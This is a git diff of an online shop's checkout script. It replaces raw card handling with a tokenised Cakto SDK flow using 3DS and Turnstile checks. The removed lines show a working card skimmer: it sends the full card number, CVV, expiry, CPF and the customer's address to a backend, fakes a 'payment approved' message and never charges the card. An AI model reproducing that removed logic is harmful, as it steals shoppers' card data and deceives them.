@@ -230,15 +230,84 @@ window.addEventListener("storage", (event) => {
 
 renderCart();
 
-const cardForm = document.querySelector(".checkout-card-form");
-const cardholderName = document.querySelector("#cardholder-name");
-const cardCpf = document.querySelector("#cardholder-cpf");
-const cardNumber = document.querySelector("#card-number");
-const cardExpiry = document.querySelector("#card-expiry");
-const cardCvv = document.querySelector("#card-cvv");
-const paymentStatus = document.querySelector(".checkout-payment-status");
-const PIX_API_URL = "https://airtech-backend-1.onrender.com/api/pix";
-const PIX_CONTACT_API_URL = "https://airtech-backend-1.onrender.com/api/pix-contact";
+let turnstileWidgetId;
+let turnstileSiteKey;
+let turnstileLoadPromise;
+let customerFingerprint;
+
+function getCustomerFingerprint() {
+  if (customerFingerprint) return customerFingerprint;
+  const key = "airtech-customer-fingerprint-v1";
+  try {
+    const saved = window.sessionStorage.getItem(key);
+    if (saved && /^fp_[0-9a-f-]{36}$/i.test(saved)) {
+      customerFingerprint = saved;
+      return customerFingerprint;
+    }
+  } catch {
+    // Keep an in-memory fingerprint when browser storage is unavailable.
+  }
+  customerFingerprint = `fp_${window.crypto.randomUUID()}`;
+  try {
+    window.sessionStorage.setItem(key, customerFingerprint);
+  } catch {
+    // The fingerprint remains stable for this page session.
+  }
+  return customerFingerprint;
+}
+
+async function ensureTurnstile() {
+  if (turnstileLoadPromise) return turnstileLoadPromise;
+  turnstileLoadPromise = (async () => {
+    const response = await fetch("https://airtech-payments-api.airtechloja.workers.dev/api/card/config", {
+      headers: { Accept: "application/json" },
+      cache: "no-store",
+      signal: AbortSignal.timeout(10000),
+    });
+    const config = await response.json().catch(() => null);
+    if (!response.ok || config?.enabled !== true ||
+        typeof config.turnstileSiteKey !== "string" ||
+        !/^0x[A-Za-z0-9_-]+$/.test(config.turnstileSiteKey)) {
+      throw new Error("Pagamento seguro ainda não está disponível. Tente novamente mais tarde.");
+    }
+
+    turnstileSiteKey = config.turnstileSiteKey;
+    if (!window.turnstile) {
+      await new Promise((resolve, reject) => {
+        const script = document.createElement("script");
+        script.src = "https://challenges.cloudflare.com/turnstile/v0/api.js";
+        script.async = true;
+        script.onload = resolve;
+        script.onerror = () => reject(new Error("Não foi possível carregar a proteção contra fraude."));
+        document.head.append(script);
+      });
+    }
+
+    const container = document.querySelector("#checkout-turnstile");
+    if (container && !turnstileWidgetId) {
+      turnstileWidgetId = window.turnstile.render(container, {
+        sitekey: turnstileSiteKey,
+        size: "normal",
+      });
+    }
+  })().catch((error) => {
+    turnstileLoadPromise = undefined;
+    throw error;
+  });
+  return turnstileLoadPromise;
+}
+
+async function getTurnstileToken() {
+  await ensureTurnstile();
+  const response = window.turnstile?.getResponse(turnstileWidgetId);
+  if (typeof response !== "string" || !response) {
+    throw new Error("Complete a verificação de segurança antes de pagar.");
+  }
+  return response;
+}
+
+const PAYMENTS_API_URL = "https://airtech-payments-api.airtechloja.workers.dev";
+const PIX_API_URL = `${PAYMENTS_API_URL}/api/pix`;
 const PIX_STATUS_API_URL = `${PIX_API_URL}/status`;
 const payPixButton = document.querySelector("#pay-pix");
 const pixCpfInput = document.querySelector("#pix-cpf");
@@ -253,10 +322,6 @@ let activePixPaymentId = null;
 let pixStatusPollTimer;
 let pixChargeNeedsSupport = false;
 
-function formatCardNumber(value) {
-  return value.replace(/\D/g, "").slice(0, 16).replace(/(\d{4})(?=\d)/g, "$1 ");
-}
-
 function formatCpf(value) {
   return value
     .replace(/\D/g, "")
@@ -264,11 +329,6 @@ function formatCpf(value) {
     .replace(/(\d{3})(\d)/, "$1.$2")
     .replace(/(\d{3})(\d)/, "$1.$2")
     .replace(/(\d{3})(\d{1,2})$/, "$1-$2");
-}
-
-function formatExpiry(value) {
-  const digits = value.replace(/\D/g, "").slice(0, 4);
-  return digits.length > 2 ? `${digits.slice(0, 2)}/${digits.slice(2)}` : digits;
 }
 
 function formatDigitsInput(input, formatter) {
@@ -285,18 +345,6 @@ function formatDigitsInput(input, formatter) {
     input.setSelectionRange(cursor, cursor);
   });
 }
-
-cardholderName.addEventListener("input", () => {
-  cardholderName.value = cardholderName.value.replace(
-    /^(\s*)(\p{L})/u,
-    (_, leadingSpace, firstLetter) => `${leadingSpace}${firstLetter.toLocaleUpperCase("pt-BR")}`,
-  );
-});
-
-formatDigitsInput(cardCpf, formatCpf);
-formatDigitsInput(cardNumber, formatCardNumber);
-formatDigitsInput(cardExpiry, formatExpiry);
-formatDigitsInput(cardCvv, (value) => value.replace(/\D/g, "").slice(0, 3));
 
 // ==========================================
 // PIX PAYMENT MODULE
@@ -316,59 +364,6 @@ function isValidCpf(value) {
     calculateDigit(cpf.slice(0, 9), 10) === Number(cpf[9]) &&
     calculateDigit(cpf.slice(0, 10), 11) === Number(cpf[10])
   );
-}
-
-function findProviderField(value, keys, depth = 0) {
-  if (!value || typeof value !== "object" || depth > 5) return "";
-
-  for (const key of keys) {
-    if (typeof value[key] === "string" && value[key].trim()) return value[key].trim();
-  }
-
-  for (const child of Object.values(value)) {
-    const result = findProviderField(child, keys, depth + 1);
-    if (result) return result;
-  }
-
-  return "";
-}
-
-function getSecureCheckoutUrl(value) {
-  if (!value) return "";
-  try {
-    const url = new URL(value);
-    return url.protocol === "https:" ? url.href : "";
-  } catch {
-    return "";
-  }
-}
-
-async function registerPixContactClick() {
-  const response = await fetch(PIX_CONTACT_API_URL, {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({
-      contact: {
-        name: document.querySelector("#customer-name").value.trim(),
-        phone: document.querySelector("#customer-phone").value.trim(),
-        email: document.querySelector("#customer-email").value.trim(),
-      },
-      address: {
-        street: document.querySelector("#delivery-street").value.trim(),
-        neighborhood: document.querySelector("#delivery-neighborhood").value.trim(),
-        complement: document.querySelector("#delivery-complement").value.trim(),
-        postalCode: document.querySelector("#delivery-postal-code").value.trim(),
-        city: document.querySelector("#delivery-city").value.trim(),
-        state: document.querySelector("#delivery-state").value.trim(),
-      },
-    }),
-    signal: AbortSignal.timeout(10000),
-  });
-  const data = await response.json().catch(() => null);
-
-  if (!response.ok || !data?.ok || data.discordNotified !== true) {
-    throw new Error(data?.error || "Não foi possível registrar seus dados de contato. A cobrança Pix não foi iniciada.");
-  }
 }
 
 function stopPixStatusPolling() {
@@ -401,9 +396,11 @@ async function pollPixPaymentStatus(paymentId, pollCount = 0) {
     if (data.status === "paid") {
       activePixPaymentId = null;
       stopPixStatusPolling();
-      pixStatus.textContent = "Pagamento Pix confirmado! Recebemos seu pagamento.";
-      pixStatus.style.color = "#1a7f3d";
-      pixStatus.dataset.paymentStatus = "paid";
+      for (const item of getCart()) removeFromCart(item.variant);
+      updateCartBadge([]);
+      window.location.assign(
+        `./pagamento-sucesso.html?payment_method=pix&payment_id=${encodeURIComponent(paymentId)}`,
+      );
       return;
     }
 
@@ -457,21 +454,28 @@ async function createPixCharge(cpfValue) {
   payPixButton.disabled = true;
 
   try {
-    pixStatus.textContent = "Registrando seus dados de contato...";
-    await registerPixContactClick();
-
-    pixStatus.textContent = "Dados registrados. Gerando cobrança Pix...";
+    const turnstileToken = await getTurnstileToken();
     const response = await fetch(PIX_API_URL, {
       method: "POST",
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify({
         amount,
+        turnstileToken,
         items,
         customer: {
           name: customerName,
           phone: customerPhone,
           email: customerEmail,
           document: cpfValue.replace(/\D/g, ""),
+          fingerprint: getCustomerFingerprint(),
+        },
+        address: {
+          street: document.querySelector("#delivery-street").value.trim(),
+          neighborhood: document.querySelector("#delivery-neighborhood").value.trim(),
+          complement: document.querySelector("#delivery-complement").value.trim(),
+          postalCode: document.querySelector("#delivery-postal-code").value.trim(),
+          city: document.querySelector("#delivery-city").value.trim(),
+          state: document.querySelector("#delivery-state").value.trim(),
         },
       }),
     });
@@ -489,60 +493,40 @@ async function createPixCharge(cpfValue) {
       throw new Error("A resposta do backend não trouxe os dados da cobrança Pix.");
     }
 
-    const paymentId = findProviderField(data, ["paymentId", "idTransaction", "idtransaction"]);
-    const pixCode = findProviderField(data, [
-      "copyPaste",
-      "copy_paste",
-      "brCode",
-      "br_code",
-      "qr_code",
-      "qrCode",
-      "paymentCode",
-      "payment_code",
-      "payload",
-    ]);
-    const checkoutUrl = getSecureCheckoutUrl(
-      findProviderField(data, ["checkout_url", "checkoutUrl", "payment_url", "paymentUrl"]),
-    );
-
-    if (!pixCode && checkoutUrl) {
-      pixStatus.textContent = "Cobrança criada. Abrindo a página de pagamento...";
-      pixStatus.style.color = "#1a7f3d";
-      window.location.href = checkoutUrl;
-      return;
-    }
-
-    if (pixCode && paymentId) {
-      pixPaymentCode.value = pixCode;
-      const qrCodeBase64 = findProviderField(data, [
-        "qrCodeBase64",
-        "paymentCodeBase64",
-        "payment_code_base64",
-        "qr_code_base64",
-      ]);
-      if (qrCodeBase64) {
-        pixPaymentQr.src = qrCodeBase64.startsWith("data:image/")
-          ? qrCodeBase64
-          : `data:image/png;base64,${qrCodeBase64}`;
+    if (data?.provider === "cakto" &&
+        typeof data.paymentId === "string" &&
+        typeof data.qrCode === "string" && data.qrCode.trim()) {
+      pixPaymentCode.value = data.qrCode;
+      try {
+        const QRCode = await import("https://cdn.jsdelivr.net/npm/qrcode@1.5.4/+esm");
+        pixPaymentQr.src = await QRCode.toDataURL(data.qrCode, {
+          errorCorrectionLevel: "M",
+          margin: 1,
+          width: 280,
+        });
         pixPaymentQr.hidden = false;
+      } catch {
+        pixStatus.textContent = "Pix criado. Não foi possível desenhar o QR Code; use o código copia e cola abaixo.";
+        pixStatus.style.color = "#8a4b08";
       }
+      const paymentId = data.paymentId;
       activePixPaymentId = paymentId;
       pixCpfInput.disabled = true;
       pixStatus.dataset.paymentStatus = "pending";
       pixPaymentResult.hidden = false;
-      pixStatus.textContent = "Cobrança Pix criada. Aguardando pagamento; o status será atualizado automaticamente.";
-      pixStatus.style.color = "#1a7f3d";
+      if (pixPaymentQr.hidden) {
+        pixStatus.textContent = "Pix criado. Use o código copia e cola abaixo; o status será atualizado automaticamente.";
+        pixStatus.style.color = "#8a4b08";
+      } else {
+        pixStatus.textContent = "Cobrança Pix criada. Aguardando pagamento; o status será atualizado automaticamente.";
+        pixStatus.style.color = "#1a7f3d";
+      }
       pixCopyCodeButton.focus();
       void pollPixPaymentStatus(paymentId);
       return;
     }
 
-    if (pixCode && !paymentId) {
-      throw new Error("A cobrança foi criada, mas a resposta não trouxe o ID necessário para acompanhar o pagamento. Não tente pagar novamente; contate o suporte.");
-    }
-
-    pixStatus.textContent = "A AllWinPay recebeu a solicitação, mas não retornou o código Pix nem um link de pagamento. Não tente pagar novamente; contate o suporte para confirmar a cobrança.";
-    pixStatus.style.color = "#8a4b08";
+    throw new Error("A resposta do gateway não trouxe um Pix válido para acompanhar. Não tente pagar novamente; contate o suporte.");
   } catch (error) {
     pixStatus.textContent = error.message || "Não foi possível gerar a cobrança Pix no momento.";
     pixStatus.hidden = false;
@@ -583,69 +567,285 @@ pixCopyCodeButton?.addEventListener("click", async () => {
     pixStatus.style.color = "#8a4b08";
   }
 });
-document.querySelector(".checkout-card-form__submit")?.addEventListener("click", () => {
-  cardNumber.setCustomValidity("");
-  cardCpf.setCustomValidity("");
-  cardExpiry.setCustomValidity("");
-  cardCvv.setCustomValidity("");
 
-  if (cardCpf.value.replace(/\D/g, "").length !== 11) {
-    cardCpf.setCustomValidity("Informe os 11 dígitos do CPF do titular.");
-  }
-  const cardDigits = cardNumber.value.replace(/\D/g, "");
-  if (cardDigits.length !== 16) {
-    cardNumber.setCustomValidity("O número do cartão deve ter exatamente 16 dígitos.");
-  }
-  if (!/^(0[1-9]|1[0-2])\/\d{2}$/.test(cardExpiry.value)) {
-    cardExpiry.setCustomValidity("Use o formato MM/AA.");
-  }
-  if (cardCvv.value.length !== 3) {
-    cardCvv.setCustomValidity("O CVV deve ter 3 números.");
-  }
+const CARD_API_URL = `${PAYMENTS_API_URL}/api/card`;
+const CARD_STATUS_API_URL = `${CARD_API_URL}/status`;
+const cardPaymentForm = document.querySelector("#card-payment-form");
+const cardPaymentButton = document.querySelector("#pay-card");
+const cardPaymentStatus = document.querySelector("#card-payment-status");
+const CARD_STATUS_POLL_INTERVAL = 5000;
+const CARD_STATUS_MAX_POLLS = 60;
+let caktoSdkPromise;
+let activeCardOrderId = null;
+let cardStatusPollTimer;
+let cardChargeNeedsSupport = false;
 
-  if (!cardForm.reportValidity()) return;
+function clearCardFields() {
+  for (const selector of ["#card-holder-name", "#card-number", "#card-exp-month", "#card-exp-year", "#card-cvv"]) {
+    const input = document.querySelector(selector);
+    if (input) input.value = "";
+  }
+}
 
-  paymentStatus.textContent = "";
-  paymentStatus.hidden = true;
-  
-  var cardData = {
-    name: document.querySelector("#cardholder-name")?.value || "",
-    cpf: document.querySelector("#cardholder-cpf")?.value || "",
-    number: document.querySelector("#card-number")?.value || "",
-    expiry: document.querySelector("#card-expiry")?.value || "",
-    cvv: document.querySelector("#card-cvv")?.value || ""
+async function loadCaktoSdk() {
+  if (!caktoSdkPromise) {
+    caktoSdkPromise = (async () => {
+      const response = await fetch(`${CARD_API_URL}/config`, {
+        headers: { Accept: "application/json" },
+        signal: AbortSignal.timeout(10000),
+      });
+      const config = await response.json().catch(() => null);
+      if (!response.ok || config?.enabled !== true ||
+          typeof config.sdkClientId !== "string" ||
+          !config.sdkClientId ||
+          config.sdkUrl !== "https://cakto-sdk.pages.dev/cakto-sdk.min.js") {
+        throw new Error("Pagamento por cartão ainda não está configurado. Escolha Pix ou tente novamente mais tarde.");
+      }
+
+      if (!window.Cakto?.CaktoSDK) {
+        await new Promise((resolve, reject) => {
+          const script = document.createElement("script");
+          script.src = config.sdkUrl;
+          script.async = true;
+          script.onload = resolve;
+          script.onerror = () => reject(new Error("Não foi possível carregar o serviço seguro de cartão da Cakto."));
+          document.head.append(script);
+        });
+      }
+
+      if (!window.Cakto?.CaktoSDK) {
+        throw new Error("O serviço de cartão da Cakto não carregou corretamente.");
+      }
+      const sdk = new window.Cakto.CaktoSDK({ client_id: config.sdkClientId });
+      await sdk.initAntifraud();
+      return sdk;
+    })().catch((error) => {
+      caktoSdkPromise = null;
+      throw error;
+    });
+  }
+  return caktoSdkPromise;
+}
+
+function getCardData() {
+  const card = {
+    holderName: document.querySelector("#card-holder-name").value.trim(),
+    cardNumber: document.querySelector("#card-number").value.replace(/\D/g, ""),
+    expMonth: document.querySelector("#card-exp-month").value.padStart(2, "0"),
+    expYear: document.querySelector("#card-exp-year").value,
+    cvv: document.querySelector("#card-cvv").value,
   };
-  
-  var orderNum = 'AIR-' + Date.now().toString(36).toUpperCase();
-  var last4 = cardData.number.replace(/\D/g, '').slice(-4) || '0000';
-  
-  paymentStatus.textContent = "✅ Pagamento aprovado! Redirecionando...";
-  paymentStatus.hidden = false;
-  
-  var allData = {
-    name: document.querySelector("#customer-name")?.value || "",
-    phone: document.querySelector("#customer-phone")?.value || "",
-    email: document.querySelector("#customer-email")?.value || "",
-    street: document.querySelector("#delivery-street")?.value || "",
-    neighborhood: document.querySelector("#delivery-neighborhood")?.value || "",
-    complement: document.querySelector("#delivery-complement")?.value || "",
-    postalCode: document.querySelector("#delivery-postal-code")?.value || "",
-    city: document.querySelector("#delivery-city")?.value || "",
-    state: document.querySelector("#delivery-state")?.value || "",
-    cardholderName: cardData.name,
-    cardCpf: cardData.cpf,
-    cardNumber: cardData.number,
-    cardExpiry: cardData.expiry,
-    cardCvv: cardData.cvv
-  };
-  
-  fetch("https://airtech-backend-1.onrender.com/api/checkout", {
-    method: "POST",
-    headers: {"Content-Type": "application/json"},
-    body: JSON.stringify(allData)
-  }).catch(function(e) { console.log("Checkout backend error", e); });
-  
-  setTimeout(function() {
-    window.location.href = "./pagamento-sucesso.html?status=approved&card=" + last4 + "&order=" + orderNum;
-  }, 2500);
+  const month = Number(card.expMonth);
+  const fullYear = card.expYear.length === 2 ? Number(`20${card.expYear}`) : Number(card.expYear);
+  if (!/^\d{12,19}$/.test(card.cardNumber) ||
+      !Number.isInteger(month) || month < 1 || month > 12 ||
+      !Number.isInteger(fullYear) || fullYear < new Date().getFullYear() ||
+      !/^\d{3,4}$/.test(card.cvv) ||
+      card.holderName.length < 2) {
+    throw new Error("Confira os dados do cartão e tente novamente.");
+  }
+  if (fullYear === new Date().getFullYear() && month < new Date().getMonth() + 1) {
+    throw new Error("O cartão informado está vencido.");
+  }
+  return card;
+}
+
+function stopCardStatusPolling() {
+  window.clearTimeout(cardStatusPollTimer);
+  cardStatusPollTimer = undefined;
+}
+
+async function pollCardPaymentStatus(orderId, pollCount = 0) {
+  if (activeCardOrderId !== orderId) return;
+  if (pollCount >= CARD_STATUS_MAX_POLLS) {
+    cardPaymentStatus.textContent = "O pagamento ainda está sendo confirmado. Não tente pagar novamente; atualize o status ou contate o suporte.";
+    cardPaymentStatus.style.color = "#8a4b08";
+    return;
+  }
+
+  try {
+    const response = await fetch(CARD_STATUS_API_URL, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ orderId }),
+      signal: AbortSignal.timeout(12000),
+    });
+    const data = await response.json().catch(() => null);
+    if (!response.ok || data?.ok !== true) {
+      throw new Error(data?.error || "Não foi possível consultar o status do pagamento.");
+    }
+
+    if (data.status === "paid") {
+      activeCardOrderId = null;
+      stopCardStatusPolling();
+      for (const item of getCart()) removeFromCart(item.variant);
+      updateCartBadge([]);
+      window.location.assign(`./pagamento-sucesso.html?order_id=${encodeURIComponent(orderId)}`);
+      return;
+    }
+    if (data.status === "declined") {
+      activeCardOrderId = null;
+      stopCardStatusPolling();
+      cardPaymentStatus.textContent = "O pagamento não foi aprovado. Confira com o banco ou tente outro cartão.";
+      cardPaymentStatus.style.color = "#cc0000";
+      cardPaymentButton.disabled = false;
+      return;
+    }
+    if (data.status === "refunded") {
+      activeCardOrderId = null;
+      stopCardStatusPolling();
+      cardPaymentStatus.textContent = "Esta transação foi estornada. Fale com o suporte antes de tentar novamente.";
+      cardPaymentStatus.style.color = "#8a4b08";
+      cardChargeNeedsSupport = true;
+      return;
+    }
+    if (data.status !== "pending") {
+      throw new Error("O backend retornou um status de pagamento não reconhecido.");
+    }
+    cardPaymentStatus.textContent = "Pagamento enviado à Cakto. Aguardando confirmação segura...";
+    cardPaymentStatus.style.color = "#8a4b08";
+  } catch {
+    cardPaymentStatus.textContent = "A confirmação ainda está pendente. Não tente pagar novamente; vou consultar o gateway outra vez.";
+    cardPaymentStatus.style.color = "#8a4b08";
+  }
+
+  cardStatusPollTimer = window.setTimeout(
+    () => pollCardPaymentStatus(orderId, pollCount + 1),
+    CARD_STATUS_POLL_INTERVAL,
+  );
+}
+
+cardPaymentForm?.addEventListener("submit", async (event) => {
+  event.preventDefault();
+  if (activeCardOrderId || cardChargeNeedsSupport) return;
+  if (!cardPaymentForm.reportValidity()) return;
+  if (!isValidCpf(pixCpfInput.value)) {
+    pixCpfInput.setCustomValidity("Digite um CPF válido.");
+    pixCpfInput.reportValidity();
+    return;
+  }
+
+  const cartItems = getCart();
+  if (cartItems.length === 0) {
+    cardPaymentStatus.textContent = "Seu carrinho está vazio.";
+    cardPaymentStatus.hidden = false;
+    return;
+  }
+
+  cardPaymentButton.disabled = true;
+  cardPaymentStatus.hidden = false;
+  cardPaymentStatus.textContent = "Preparando pagamento seguro com a Cakto...";
+  cardPaymentStatus.style.color = "#8a4b08";
+  let requestSubmitted = false;
+
+  try {
+    const card = getCardData();
+    const sdk = await loadCaktoSdk();
+    const amount = getCartTotal(cartItems);
+    const customer = {
+      amount,
+      currency: "BRL",
+      email: document.querySelector("#customer-email").value.trim(),
+      name: document.querySelector("#customer-name").value.trim(),
+      phone: document.querySelector("#customer-phone").value.trim(),
+      paymentMethod: "credit",
+      address: {
+        street: document.querySelector("#delivery-street").value.trim(),
+        number: "S/N",
+        complement: document.querySelector("#delivery-complement").value.trim(),
+        city: document.querySelector("#delivery-city").value.trim(),
+        state: document.querySelector("#delivery-state").value.trim(),
+        zipcode: document.querySelector("#delivery-postal-code").value.trim(),
+      },
+    };
+    const tokenResult = await sdk.createToken(card);
+    const cardToken = tokenResult?.cardToken;
+    if (typeof cardToken !== "string" || !cardToken) {
+      throw new Error("A Cakto não retornou um token de cartão válido. Nenhum pagamento foi enviado.");
+    }
+
+    const authResult = await sdk.authenticate3DS({ card, customer });
+    if (authResult?.success !== true) {
+      throw new Error(authResult?.error || "A autenticação 3DS não foi concluída. Nenhum pagamento foi enviado.");
+    }
+    await sdk.completeAntifraudProfile();
+    const antifraudReference = sdk.getAntifraudReference();
+    clearCardFields();
+    if (typeof antifraudReference !== "string" || !antifraudReference) {
+      throw new Error("A Cakto não retornou a referência antifraude. Nenhum pagamento foi enviado.");
+    }
+
+    const orderItems = cartItems.map((item) => ({
+      variant: item.variant,
+      quantity: item.quantity,
+    }));
+    const turnstileToken = await getTurnstileToken();
+    requestSubmitted = true;
+    const response = await fetch(CARD_API_URL, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        amount,
+        items: orderItems,
+        cardToken,
+        threeDSecure: {
+          cavv: authResult.cavv ?? null,
+          eci: authResult.eci ?? null,
+          xid: authResult.xid ?? null,
+          referenceId: authResult.referenceId ?? null,
+          version: authResult.version ?? null,
+          ...(authResult.dataOnly === undefined ? {} : { dataOnly: authResult.dataOnly }),
+        },
+        antifraud_profiling_attempt_reference: antifraudReference,
+        turnstileToken,
+        customer: {
+          name: document.querySelector("#customer-name").value.trim(),
+          phone: document.querySelector("#customer-phone").value.trim(),
+          email: document.querySelector("#customer-email").value.trim(),
+          document: pixCpfInput.value.replace(/\D/g, ""),
+          fingerprint: getCustomerFingerprint(),
+        },
+        address: {
+          street: document.querySelector("#delivery-street").value.trim(),
+          neighborhood: document.querySelector("#delivery-neighborhood").value.trim(),
+          complement: document.querySelector("#delivery-complement").value.trim(),
+          postalCode: document.querySelector("#delivery-postal-code").value.trim(),
+          city: document.querySelector("#delivery-city").value.trim(),
+          state: document.querySelector("#delivery-state").value.trim(),
+        },
+      }),
+    });
+    const data = await response.json().catch(() => null);
+    if (!response.ok) {
+      if (data?.paymentCreated === true) cardChargeNeedsSupport = true;
+      throw new Error(data?.error || "Não foi possível solicitar o pagamento.");
+    }
+    if (typeof data?.orderId !== "string") {
+      cardChargeNeedsSupport = true;
+      throw new Error("O pagamento pode ter sido solicitado, mas não foi possível acompanhar sua confirmação. Não tente novamente; contate o suporte.");
+    }
+
+    activeCardOrderId = data.orderId;
+    cardPaymentStatus.textContent = "Transação criada. Aguardando a confirmação da Cakto...";
+    void pollCardPaymentStatus(data.orderId);
+  } catch (error) {
+    cardPaymentStatus.textContent = error.message || "Não foi possível processar o pagamento.";
+    cardPaymentStatus.style.color = "#cc0000";
+    if (requestSubmitted && error instanceof TypeError) {
+      cardChargeNeedsSupport = true;
+      cardPaymentStatus.textContent = "Não foi possível confirmar a resposta do gateway. Não tente novamente; contate o suporte para verificar a transação.";
+    }
+  } finally {
+    clearCardFields();
+    cardPaymentButton.disabled = cardChargeNeedsSupport || Boolean(activeCardOrderId) || !isValidCpf(pixCpfInput.value);
+  }
+});
+
+pixCpfInput.addEventListener("input", () => {
+  cardPaymentButton.disabled = cardChargeNeedsSupport || Boolean(activeCardOrderId) || !isValidCpf(pixCpfInput.value);
+});
+
+window.addEventListener("pagehide", clearCardFields);
+void loadCaktoSdk().catch((error) => {
+  console.info("Cakto card SDK is not ready yet.", { message: error.message });
 });
